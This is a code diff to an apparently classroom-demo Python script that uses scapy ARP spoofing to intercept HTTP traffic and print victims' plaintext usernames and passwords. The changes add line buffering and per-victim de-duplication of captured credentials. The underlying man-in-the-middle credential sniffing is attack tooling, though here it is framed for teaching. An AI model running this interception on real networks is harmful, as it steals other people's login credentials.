@@ -74,6 +74,13 @@ from urllib.parse import parse_qs
 from scapy.all import ARP, IP, TCP, Ether, Raw, get_if_hwaddr, sendp, sniff, srp1
 from scapy.arch.windows import get_windows_if_list
 
+# Live-watched during class demos rather than piped through a wrapper, so make
+# every print appear immediately instead of sitting in a buffer (like `python -u`).
+try:
+    sys.stdout.reconfigure(line_buffering=True)
+except (AttributeError, ValueError):
+    pass
+
 PORT = 3000
 SPOOF_INTERVAL = 2  # seconds between re-sent spoofed ARP replies
 
@@ -282,6 +289,12 @@ def try_parse_http(raw_bytes):
     return None
 
 
+# victim_ip -> set of (username, password) pairs already printed for that victim.
+# Scoped per victim so retransmitted packets don't spam duplicate capture lines,
+# without two different victims submitting the same dummy creds masking each other.
+_seen_credentials = {}
+
+
 def handle_packet(pkt, victim_ips):
     if not (pkt.haslayer(TCP) and pkt.haslayer(Raw)):
         return
@@ -307,6 +320,11 @@ def handle_packet(pkt, victim_ips):
         username = fields.get("username", [None])[0]
         password = fields.get("password", [None])[0]
         if username or password:
+            cred_key = (username, password)
+            seen = _seen_credentials.setdefault(victim_ip, set())
+            if cred_key in seen:
+                return
+            seen.add(cred_key)
             print(f"[{victim_ip}] [{ts}] CAPTURED PLAINTEXT LOGIN username={username} password={password}")
             return
 
